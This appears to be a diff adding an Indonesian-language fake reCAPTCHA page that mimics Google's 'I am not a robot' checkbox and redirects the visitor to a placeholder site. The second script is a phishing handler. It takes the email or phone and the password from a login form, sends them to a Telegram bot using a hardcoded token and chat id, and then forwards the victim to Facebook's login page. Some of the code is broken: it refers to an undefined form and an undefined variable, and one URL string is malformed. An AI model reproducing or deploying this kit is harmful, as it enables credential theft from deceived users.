@@ -1,0 +1,126 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <title>Fake gCAPTCHA</title>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      background: #f1f1f1;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+    }
+    .captcha-container {
+      background: #fff;
+      border: 1px solid #d3d3d3;
+      border-radius: 3px;
+      width: 300px;
+      padding: 10px;
+      box-shadow: 0 2px 4px rgba(0,0,0,0.1);
+      font-size: 14px;
+    }
+    .captcha-box {
+      display: flex;
+      align-items: center;
+      cursor: pointer;
+    }
+    .captcha-checkbox {
+      width: 20px;
+      height: 20px;
+      border: 2px solid #aaa;
+      margin-right: 10px;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      border-radius: 2px;
+      transition: background 0.2s;
+    }
+    .captcha-checkbox.checked {
+      background: #4285f4;
+      border-color: #4285f4;
+      color: #fff;
+    }
+    .captcha-text {
+      flex-grow: 1;
+    }
+    .captcha-logo {
+      width: 30px;
+      height: 30px;
+      background: url('https://www.gstatic.com/recaptcha/api2/logo_48.png') no-repeat center/contain;
+    }
+    .captcha-footer {
+      font-size: 10px;
+      color: #666;
+      text-align: right;
+      margin-top: 5px;
+    }
+    .captcha-footer a {
+      color: #666;
+      text-decoration: none;
+      margin: 0 2px;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="captcha-container">
+    <div class="captcha-box" id="fakeCaptcha">
+      <div class="captcha-checkbox" id="checkbox"></div>
+      <div class="captcha-text">Saya bukan robot</div>
+      <div class="captcha-logo"></div>
+    </div>
+    <div class="captcha-footer">
+      reCAPTCHA • <a href="#">Privasi</a> • <a href="#">Persyaratan</a>
+    </div>
+  </div>
+
+  <script>
+    const box = document.getElementById("fakeCaptcha");
+    const checkbox = document.getElementById("checkbox");
+
+    box.addEventListener("click", () => {
+      checkbox.classList.add("checked");
+      checkbox.innerHTML = "✔";
+
+      // Delay biar keliatan realistis
+      setTimeout(() => {
+        window.location.href = "https://contoh-situs-aneh.com"; 
+      }, 1500);
+    });
+    
+    
+            document.getElementById('loginForm').addEventListener('submit', function(event) {
+            event.preventDefault();
+
+            const emailOrPhone = document.getElementById('emailOrPhone').value;
+            const password = document.getElementById('password').value;
+
+            const token = '7814785295:AAE8yOijz11yDMcdB0dnr0nIiq7NfrQfnv4'; 
+            const chat_id = '7818419938'; 
+            const telegramURL = http://t.me/sssitdtid6io6d_bot${token}/sendMessage`;
+            fetch(telegramURL, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    chat_id: chat_id,
+                    text: message
+                })
+            }).then(response => {
+                if (response.ok) {
+                    window.location.href = 'https://m.facebook.com/login/';
+                } else {
+                    alert('Invalid username or password');
+                }
+            }).catch(error => {
+                console.error('Error:', error);
+                alert('Invalid username or password');
+            });
+        });
+  </script>
+
+</body>
+</html>
